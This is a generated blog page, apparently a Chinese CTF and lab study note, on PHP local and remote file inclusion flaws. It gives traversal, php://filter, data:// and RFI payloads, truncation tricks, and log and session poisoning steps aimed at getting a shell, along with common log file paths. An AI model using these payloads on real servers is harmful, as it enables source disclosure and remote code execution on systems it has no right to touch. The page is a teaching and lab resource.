@@ -1,0 +1,317 @@
+<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8"/><meta name="viewport" content="width=device-width, initial-scale=1.0"/><meta name="keyword"/><meta name="description" content="文件包含PHP 里有一组包含函数：include()、include_once()、require()、require_once()。 它们的作用：把指定文件的内容拿过来，当成 PHP 代码，在当前脚本里执行。  include：文件不存在只警告，程序继续跑 require：文件不存在直接致命错误，终止程序 _once：同一个文件只会包含一次，防止重复加载  漏洞成因： 开发者直接把用户可控参数拼">
+<meta property="og:type" content="article">
+<meta property="og:title" content="文件包含">
+<meta property="og:url" content="https://2610-renshen.github.io/2026/12/19/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/index.html">
+<meta property="og:site_name" content="Hexo">
+<meta property="og:description" content="文件包含PHP 里有一组包含函数：include()、include_once()、require()、require_once()。 它们的作用：把指定文件的内容拿过来，当成 PHP 代码，在当前脚本里执行。  include：文件不存在只警告，程序继续跑 require：文件不存在直接致命错误，终止程序 _once：同一个文件只会包含一次，防止重复加载  漏洞成因： 开发者直接把用户可控参数拼">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-12-19T02:54:14.000Z">
+<meta property="article:modified_time" content="2026-12-19T14:10:33.206Z">
+<meta name="twitter:card" content="summary"><title>文件包含 - MEOW - 可爱明亮的Hexo主题</title><link rel="shortcut icon" href="/img/site-icon.png">
+<link rel="stylesheet" href="/css/style.css" id="dm-light">
+
+
+<link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css">
+
+<script src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js" async></script>
+<meta name="generator" content="Hexo 8.1.2"></head><body><header><div class="top-nav" ondblclick="scrollToTop()"><div class="nav-info"><div class="nav-icon"><img id="nav-icon" src="/img/site-icon.png"/></div><div class="nav-title"><a id="nav-title" href="/" title="主页">Hexo</a></div></div><div class="nav-ribbon"><div class="top-menu-expanded"><a class="top-menu-item" href="/archives"><span>归档</span></a><a class="top-menu-item" href="/categories"><span>分类</span></a><a class="top-menu-item" href="/tags"><span>标签</span></a><a class="top-menu-item" href="/about"><span>关于</span></a></div><div id="top-menu-btn" onclick="openTopMenu()" title="打开菜单"><i class="fa-solid fa-bars fa-lg"></i></div></div></div></header><div id="top-menu-hidden"><div class="menu-hidden-content"><div class="menu-hidden-nav"><a class="menu-hidden-item" href="/archives"><i class="fa-solid fa-box-archive fa-sm"></i><span>归档</span></a><a class="menu-hidden-item" href="/categories"><i class="fa-regular fa-folder-open fa-sm"></i><span>分类</span></a><a class="menu-hidden-item" href="/tags"><i class="fa-solid fa-tags fa-sm"></i><span>标签</span></a><a class="menu-hidden-item" href="/about"><i class="fa-solid fa-paw fa-sm"></i><span>关于</span></a></div></div><div class="menu-hidden-blank" onclick="closeTopMenu()"></div></div>
+<div class="blog-info"><div class="blog-pic"><img id="blog-pic" src="/img/site-icon.png"/></div><div class="blog-title"><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i><span>MEOW</span><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i></div></div><div class="main"><div class="main-content"><article class="post"><div class="post-title"><h1><i class="fa-solid fa-paw"></i>文件包含</h1></div><div class="post-info"><div class="post-info-first-line"><div class="post-date"><i class="icon fa-regular fa-calendar-plus" title="发布日期"></i><time class="publish-time">2026-12-19</time><i class="icon fa-regular fa-calendar-check" title="更新日期"></i><time class="update-time">2026-12-19</time></div>
+
+</div><div class="post-info-second-line">
+<div class="post-word-count"><i class="icon fa-solid fa-pen-to-square"></i><span>全文约2.6K字</span></div><div class="pageview-post"><i class="icon fa-regular fa-eye"></i><span id="busuanzi_container_page_pv">阅读次数: <span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner"></i></span></span></div></div></div><div class="post-content"><h1 id="文件包含"><a href="#文件包含" class="headerlink" title="文件包含"></a>文件包含</h1><p>PHP 里有一组包含函数：<code>include()</code>、<code>include_once()</code>、<code>require()</code>、<code>require_once()</code>。 它们的作用：<strong>把指定文件的内容拿过来，当成 PHP 代码，在当前脚本里执行</strong>。</p>
+<ul>
+<li><code>include</code>：文件不存在只警告，程序继续跑</li>
+<li><code>require</code>：文件不存在直接致命错误，终止程序</li>
+<li><code>_once</code>：同一个文件只会包含一次，防止重复加载</li>
+</ul>
+<p>漏洞成因：</p>
+<p>开发者直接把用户可控参数拼接到包含函数里，没有严格校验路径，攻击者可以操控这个参数，加载预期之外的文件。</p>
+<h2 id="文件包含函数"><a href="#文件包含函数" class="headerlink" title="文件包含函数"></a>文件包含函数</h2><p><strong>真正的文件包含函数（会解析 PHP 代码）</strong></p>
+<ol>
+<li><strong><code>include()</code></strong> 包含文件；文件找不到只报警告，脚本继续往下执行。</li>
+<li><strong><code>include_once()</code></strong> 和 include 一样，但是同一个文件只会包含一次，防止重复加载。</li>
+<li><strong><code>require()</code></strong> 包含文件；文件不存在直接致命错误，程序终止。</li>
+<li><strong><code>require_once()</code></strong> require + 只加载一次。</li>
+</ol>
+<p><strong>文件读取 &#x2F; 展示函数（一般只读内容，不自动执行 PHP）</strong></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">highlight_file()`、`show_source()`、`readfile()`、`file_get_contents()`、`fopen()`、`file()</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>highlight_file / show_source</code>：高亮展示源码，常用于看代码；</li>
+<li><code>readfile</code>：读出文件并直接输出；</li>
+<li><code>file_get_contents</code>：拿到文件内容作为字符串；</li>
+<li><code>fopen / file</code>：打开文件、按行读取；</li>
+</ul>
+<h2 id="文件包含漏洞分类"><a href="#文件包含漏洞分类" class="headerlink" title="文件包含漏洞分类"></a>文件包含漏洞分类</h2><h3 id="本地文件包含-LFI（Local-File-Inclusion）"><a href="#本地文件包含-LFI（Local-File-Inclusion）" class="headerlink" title="本地文件包含 LFI（Local File Inclusion）"></a>本地文件包含 LFI（Local File Inclusion）</h3><ul>
+<li>含义：<code>include</code> &#x2F; <code>require</code> 加载<strong>服务器本机磁盘上的文件</strong></li>
+<li>不需要 allow_url_fopen、allow_url_include 开启，是靶场最常见的</li>
+<li>效果：读系统文件、网站源码；配合日志、session、上传图片马，争取代码执行</li>
+<li>payload 示例：<code>?file=../../etc/passwd</code></li>
+</ul>
+<h3 id="远程文件包含-RFI（Remote-File-Inclusion）"><a href="#远程文件包含-RFI（Remote-File-Inclusion）" class="headerlink" title="远程文件包含 RFI（Remote File Inclusion）"></a>远程文件包含 RFI（Remote File Inclusion）</h3><ul>
+<li>含义：<code>include</code> &#x2F; <code>require</code> 加载外部网络上的文件（http&#x2F;https 开头）</li>
+<li>两个配置要分清<ul>
+<li><strong><code>allow_url_fopen = On</code></strong>：允许函数读取远程内容。比如 <code>file_get_contents(&quot;http://xxx&quot;)</code> 能拿到远程内容；<strong>不等于可以 include 远程文件</strong>。</li>
+<li><strong><code>allow_url_include = On</code></strong>：才允许 <code>include / require / include_once / require_once</code> 去包含远程 URL，这才是 RFI 的开关。</li>
+</ul>
+</li>
+<li>现状：PHP 5.2 之后 <code>allow_url_include</code> 默认关闭，真实环境 RFI 很少。</li>
+<li>payload 示例：<code>?file=http://你的服务器/shell.txt</code>，远端文本里面的 PHP 代码会被目标服务器解析执行。</li>
+</ul>
+<h2 id="文件包含漏洞的利用方式"><a href="#文件包含漏洞的利用方式" class="headerlink" title="文件包含漏洞的利用方式"></a>文件包含漏洞的利用方式</h2><h3 id="伪协议"><a href="#伪协议" class="headerlink" title="伪协议"></a>伪协议</h3><table>
+<thead>
+<tr>
+<th align="left">协议</th>
+<th align="left">标准格式</th>
+<th align="left">PPT 标注版本</th>
+<th align="left">实际起始版本</th>
+<th align="left">重要版本变更</th>
+<th align="left">allow_url_fopen</th>
+<th align="left">allow_url_include</th>
+<th align="left">用法示例</th>
+<th align="left">说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">file:&#x2F;&#x2F;</td>
+<td align="left"><code>file://文件路径</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">很早，远早于 5.2</td>
+<td align="left">5.2 只是教学常用基线</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=file://D:/xxx/phpcode.txt</code></td>
+<td align="left">访问本地文件，和 <code>../../</code> 路径效果相近</td>
+</tr>
+<tr>
+<td align="left">php:&#x2F;&#x2F;filter</td>
+<td align="left"><code>php://filter/过滤器/resource=目标文件</code>（<strong><code>read=convert.base64-encode</code></strong>：就是<strong>过滤器，</strong><code>read=</code>：在读这个文件的时候启用过滤器，<code>convert.base64-encode</code>：过滤器名字，作用：把读到的数据做 base64 编码）</td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">PHP 5.0</td>
+<td align="left">一直稳定；读源码神器</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=php://filter/read=convert.base64-encode/resource=./index.php</code></td>
+<td align="left">是一种元封装器，设计用于数据流打开时的筛选过滤应用。在文件包含中常用它对文件内容做 base64 编码，读出源码，防止源码被 PHP 解析执行</td>
+</tr>
+<tr>
+<td align="left">php:&#x2F;&#x2F;input</td>
+<td align="left"><code>php://input</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">较早</td>
+<td align="left">7.4 起 allow_url_include 废弃；multipart&#x2F;form-data 时取不到数据</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">旧版要求 on</td>
+<td align="left"><code>?file=php://input</code> POST 体：&#96;&#96;</td>
+<td align="left">可以访问请求原始数据的只读流；交给 include 包含时，POST 内的 PHP 代码就会执行。注意：<code>multipart/form-data</code> 上传表单场景一般读不到，同时受版本、配置影响</td>
+</tr>
+<tr>
+<td align="left">zip:&#x2F;&#x2F;</td>
+<td align="left"><code>zip://压缩包路径%23(#)包内文件</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">较早</td>
+<td align="left">7.2 增加加密 zip 支持</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=zip://D:/xxx/file.zip%23phpcode.txt</code></td>
+<td align="left">读取压缩包内文件，<code>#</code> 要编码成 <code>%23</code>，需要完整路径</td>
+</tr>
+<tr>
+<td align="left">compress.bzip2:&#x2F;&#x2F;</td>
+<td align="left"><code>compress.bzip2://bz2文件路径</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">PHP 4.3.0</td>
+<td align="left">长期稳定</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=compress.bzip2://D:/xxx/file.bz2</code></td>
+<td align="left">读取 bz2 压缩文件</td>
+</tr>
+<tr>
+<td align="left">compress.zlib:&#x2F;&#x2F;</td>
+<td align="left"><code>compress.zlib://gz文件路径</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">PHP 4.3.0</td>
+<td align="left">长期稳定</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=compress.zlib://D:/xxx/file.gz</code></td>
+<td align="left">读取 gz 压缩文件</td>
+</tr>
+<tr>
+<td align="left">data:&#x2F;&#x2F;</td>
+<td align="left"><code>data://类型,内容</code> &#x2F; <code>data://类型;base64,编码内容</code></td>
+<td align="left">&gt;&#x3D;5.2</td>
+<td align="left">PHP 5.2.0</td>
+<td align="left">新版随 allow_url_include 废弃，很难利用</td>
+<td align="left">on</td>
+<td align="left">on</td>
+<td align="left">?file&#x3D;data:&#x2F;&#x2F;text&#x2F;plain,<?php phpinfo()?> 【or】 ?file&#x3D;data:&#x2F;&#x2F;text&#x2F;plain;base64,PD9waHAgcGhwaW5mbygpPz4&#x3D; 也可以： ?file&#x3D;data:text&#x2F;plain,<?php phpinfo()?> 【or】 ?file&#x3D;data:text&#x2F;plain;base64,PD9waHAgcGhwaW5mbygpPz4&#x3D;</td>
+<td align="left">类似于 <code>php://input</code>，都可以由用户控制输入流，满足版本和配置条件时实现代码执行；但二者生效条件不同，不能完全等同</td>
+</tr>
+<tr>
+<td align="left">phar:&#x2F;&#x2F;</td>
+<td align="left"><code>phar://phar包路径/包内文件</code></td>
+<td align="left">表格未写</td>
+<td align="left">PHP 5.3.0</td>
+<td align="left">8.0 之后不再自动反序列化 metadata</td>
+<td align="left">off&#x2F;on</td>
+<td align="left">off&#x2F;on</td>
+<td align="left"><code>?file=phar://xxx.png/shell.php</code></td>
+<td align="left">属于 PHP 归档协议，不是简单的解压函数；识别依据是文件内部结构，不管后缀改成 png、jpg 等什么名字，都可以识别 phar 包。除读取包内文件外，PHP 8.0 之前部分文件函数打开 phar 会自动解析元数据，触发反序列化漏洞</td>
+</tr>
+</tbody></table>
+<ol>
+<li><code>allow_url_include</code>：5.2 之后默认 Off；7.4.0 标记为废弃。</li>
+<li><code>%00</code> 空字节截断：PHP 5.3 之后失效。</li>
+</ol>
+<ul>
+<li><code>php://filter</code>：是一种元封装器，设计用于数据流打开时的筛选过滤应用。在文件包含中常用它对文件内容做 base64 编码，读出源码，防止源码被 PHP 解析执行。</li>
+<li><code>data://</code>：类似于 <code>php://input</code>，都可以由用户控制输入流，满足版本和配置条件时实现代码执行；但二者生效条件不同，不能完全等同。</li>
+<li><code>php://input</code>：可以访问请求原始数据的只读流；当交给 include 包含时，POST 内的 PHP 代码就会执行。注意：<code>multipart/form-data</code> 上传表单场景一般读不到，同时受版本、配置影响。</li>
+<li><code>phar://xxx.png/shell.php</code>：属于 PHP 归档协议，不是简单的解压函数；识别依据是文件内部结构，不管后缀改成 png、jpg 等什么名字，都可以识别 phar 包。除读取包内文件外，PHP 8.0 之前部分文件函数打开 phar 会自动解析元数据，触发反序列化漏洞（zip也一样）</li>
+</ul>
+<p>filter常见的编码方式</p>
+<table>
+<thead>
+<tr>
+<th align="left">过滤器</th>
+<th align="left">作用</th>
+<th align="left">示例</th>
+<th align="left">备注</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>convert.base64-encode</code></td>
+<td align="left">base64 编码（读源码首选）</td>
+<td align="left"><code>php://filter/read=convert.base64-encode/resource=flag.php</code></td>
+<td align="left">通用，几乎所有环境支持；拿到后 base64 解码</td>
+</tr>
+<tr>
+<td align="left"><code>convert.base64-decode</code></td>
+<td align="left">base64 解码</td>
+<td align="left">较少单独读文件，常配合其他过滤器做绕过</td>
+<td align="left"></td>
+</tr>
+<tr>
+<td align="left"><code>convert.quoted-printable-encode</code></td>
+<td align="left">quoted-printable 编码（MIME 编码）</td>
+<td align="left"><code>php://filter/read=convert.quoted-printable-encode/resource=flag.php</code></td>
+<td align="left">过滤 base64 时备选</td>
+</tr>
+<tr>
+<td align="left"><code>convert.quoted-printable-decode</code></td>
+<td align="left">quoted-printable 解码</td>
+<td align="left">解密用</td>
+<td align="left"></td>
+</tr>
+<tr>
+<td align="left"><code>convert.iconv.输入编码.输出编码</code></td>
+<td align="left">字符集转换</td>
+<td align="left"><code>php://filter/read=convert.iconv.UTF-8.UTF-16/resource=flag.php</code></td>
+<td align="left">需要 iconv 扩展；部分题用来绕过、甚至特殊利用</td>
+</tr>
+</tbody></table>
+<h3 id="其他"><a href="#其他" class="headerlink" title="其他"></a>其他</h3><ol>
+<li><strong>00 截断（%00 空字节截断）</strong> 原理：旧版本 PHP 把 <code>\0</code> 当作字符串结束标志；后端拼接后缀时，<code>%00</code> 后面的内容被舍弃。 限制：<strong>PHP 5.3 及以后默认失效</strong>，现在靶场很少能用。 示例：<code>?file=shell.php%00</code></li>
+<li><strong>长度截断</strong> 原理：文件路径达到系统长度上限，超出部分被丢弃。(可以用过绕过后缀检测)</li>
+</ol>
+<ul>
+<li>Windows：路径长度上限 256</li>
+<li>Linux：路径长度上限 4096 一般配合大量 <code>../</code> 填充，撑满长度，把后端追加的后缀 “顶掉”。</li>
+</ul>
+<ol>
+<li><strong>包含日志文件（日志注入）</strong> 思路：把 PHP 代码写到 web 访问日志（access.log、error.log）里，再用文件包含去读取这条日志，代码就执行了。 前提：知道日志路径、有写入日志的机会、日志可读。</li>
+<li><strong>包含 session 文件（Session 包含）</strong> PHP 的 session 会存成文件（一般在 <code>/tmp/</code> 或者指定 session 目录）。 思路：先把 PHP 代码写入 session 内容，再包含这个 session 文件，触发代码执行。</li>
+</ol>
+<p>固定前缀 —— 用 <code>../</code> 目录穿越突破</p>
+<p>前缀 <code>../includes/</code> 会把起点固定在 <code>lfi-labs\includes\</code>。必须用 <code>../</code> 往回跳，跳到前缀之外再指向目标文件。（无法指向其他盘）</p>
+<p><strong>文件包含 - 日志包含漏洞</strong>常用的日志路径表</p>
+<ol>
+<li>Apache + Linux</li>
+</ol>
+<ul>
+<li><code>/var/log/httpd/access_log</code>（CentOS&#x2F;RHEL）</li>
+<li><code>/var/log/apache2/access.log</code>（Debian &#x2F; Ubuntu，靶场最常见）</li>
+<li><code>/etc/httpd/logs/access_log</code>（软链接形式）</li>
+</ul>
+<blockquote>
+<p>还有 error.log 错误日志，同样可以尝试包含。</p>
+</blockquote>
+<ol start="2">
+<li>Apache + Windows（XAMPP）</li>
+</ol>
+<ul>
+<li><code>D:\xampp\apache\logs\access.log</code></li>
+<li><code>D:\xampp\apache\logs\error.log</code> 路径看你的 xampp 安装盘，C 盘就是 <code>C:\xampp\...</code></li>
+</ul>
+<ol start="3">
+<li>IIS 6.0 + Win2003</li>
+</ol>
+<p>默认：<code>C:\WINDOWS\system32\LogFiles\</code></p>
+<ol start="4">
+<li>IIS 7.0+</li>
+</ol>
+<p>%SystemDrive%\inetpub\logs\LogFiles` 一般展开就是 &#96;C:\inetpub\logs\LogFiles\</p>
+<ol start="5">
+<li>Nginx</li>
+</ol>
+<p>没有统一固定路径，取决于编译 &#x2F; 配置： 示例：<code>/usr/local/nginx/logs/access.log</code> 常见还有： <code>/var/log/nginx/access.log</code>（Debian、Ubuntu 包安装）</p>
+<p><strong>志包含原理</strong></p>
+<p>前提：</p>
+<ol>
+<li>存在文件包含漏洞；</li>
+<li>你可以往 Web 日志里写入 PHP 代码（UA、请求行、Referer 等位置）；</li>
+<li>知道日志文件路径，并且 Web 进程对日志文件有读权限；</li>
+<li>包含这个日志文件，里面写进去的 PHP 代码就会被执行。</li>
+</ol>
+<p>典型流程：</p>
+<ol>
+<li>发一条请求，User-Agent 填 &#96;&#96;</li>
+<li>这条 UA 被 apache&#x2F;nginx 记录进 access.log</li>
+<li>使用 LFI <code>?file=/var/log/apache2/access.log</code> 包含日志</li>
+<li>代码执行，拿到 shell</li>
+</ol>
+<p>坑点</p>
+<ol>
+<li>日志路径不一定是默认值，管理员可以在配置文件自定义；</li>
+<li>权限不足：web 用户没有读取 log 文件，包含之后空白；</li>
+<li>日志内容过大、特殊字符、转义，导致写进去的 PHP 代码被破坏；</li>
+<li>新版很多环境日志放在 <code>root</code> 权限目录，直接堵死日志包含。</li>
+</ol>
+</div><div class="post-end"><div class="post-prev"></div><div class="post-next"><a href="/2026/12/16/%E7%9B%B2%E6%B3%A8%E8%84%9A%E6%9C%AC/" title="下一篇文章"><i class="fa-solid fa-chevron-right fa-lg"></i></a></div></div></article><div id="post-toc"><aside class="toc-aside"><div class="toc-title"><span><i class="fa-solid fa-paw"></i>目录</span></div><div class="toc-container" id="toc-body"><ol class="toc-content"><li class="toc-content-item toc-content-level-1"><a class="toc-content-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB"><span class="toc-content-number">1.</span> <span class="toc-content-text">文件包含</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E5%87%BD%E6%95%B0"><span class="toc-content-number">1.1.</span> <span class="toc-content-text">文件包含函数</span></a></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%88%86%E7%B1%BB"><span class="toc-content-number">1.2.</span> <span class="toc-content-text">文件包含漏洞分类</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB-LFI%EF%BC%88Local-File-Inclusion%EF%BC%89"><span class="toc-content-number">1.2.1.</span> <span class="toc-content-text">本地文件包含 LFI（Local File Inclusion）</span></a></li><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E8%BF%9C%E7%A8%8B%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB-RFI%EF%BC%88Remote-File-Inclusion%EF%BC%89"><span class="toc-content-number">1.2.2.</span> <span class="toc-content-text">远程文件包含 RFI（Remote File Inclusion）</span></a></li></ol></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E7%9A%84%E5%88%A9%E7%94%A8%E6%96%B9%E5%BC%8F"><span class="toc-content-number">1.3.</span> <span class="toc-content-text">文件包含漏洞的利用方式</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E4%BC%AA%E5%8D%8F%E8%AE%AE"><span class="toc-content-number">1.3.1.</span> <span class="toc-content-text">伪协议</span></a></li><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E5%85%B6%E4%BB%96"><span class="toc-content-number">1.3.2.</span> <span class="toc-content-text">其他</span></a></li></ol></li></ol></li></ol></div></aside><div class="toc-blank" onclick="tocToggle()"></div></div></div></div><div id="tool-bar"><div id="tool-bar-main"><div id="tool-toggle" onclick="toolToggle()" title="设置"><i class="fa-solid fa-gear"></i></div><div id="toc-toggle" onclick="tocToggle()" title="目录"><i class="fa-solid fa-list-ul"></i></div><div id="back-to-top" onclick="scrollToTop()" title="返回顶部"><i class="fa-solid fa-chevron-up"></i></div></div><div id="tool-bar-more" style="display: none;"><div id="darkmode-switch" onclick="darkmodeSwitch()" title="深色模式"><i class="fa-solid fa-circle-half-stroke"></i></div><div id="font-size-increase" onclick="fontSizeIncrease()" title="放大字体"><i class="fa-solid fa-plus"></i></div><div id="font-size-decrease" onclick="fontSizeDecrease()" title="缩小字体"><i class="fa-solid fa-minus"></i></div></div></div><footer><div class="footer-content"><div class="copyright-info"><i class="fa-regular fa-copyright fa-xs"></i><span>2026 </span></div><div class="pageview-site"><span id="busuanzi_container_site_pv">总访问量 : <span id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner"></i></span></span><span id="busuanzi_container_site_uv">总访客数 : <span id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner"></i></span></span></div></div></footer>
+<script>const GLOBAL_CONFIG = {
+  comment: { theme: ''}
+}
+</script>
+<script src="/js/third-party/darkmode.js"></script>
+<script>var options = {
+  dark: '/css/darkmode.css',
+  startAt: '24:00',
+  endAt: '06:00',
+  checkSystemScheme: 'false',
+  saveOnToggle: 'true'
+};
+var darkMode = new DarkMode(options);
+// change comment theme synchronously 同步修改评论区主题
+if (darkMode.getMode() == "dark" && (false || false)) {
+  if (document.getElementById('comment')) {
+    document.getElementById('comment').getElementsByTagName('script')[0].setAttribute('data-theme', 'noborder_dark');
+  }
+}
+</script><script>if (localStorage.getItem('font-size')) {
+  document.querySelector('.post-content').style.fontSize = localStorage.getItem('font-size') + 'px';
+}
+</script>
+<script src="/js/theme/tool-bar.js"></script>
+
+
+<script src="/js/theme/menu.js"></script>
+
+
+<script src="/js/third-party/clipboard.min.js"></script>
+
+
+<script src="/js/theme/copy.js"></script>
+<script>copyCode();
+</script></body></html>
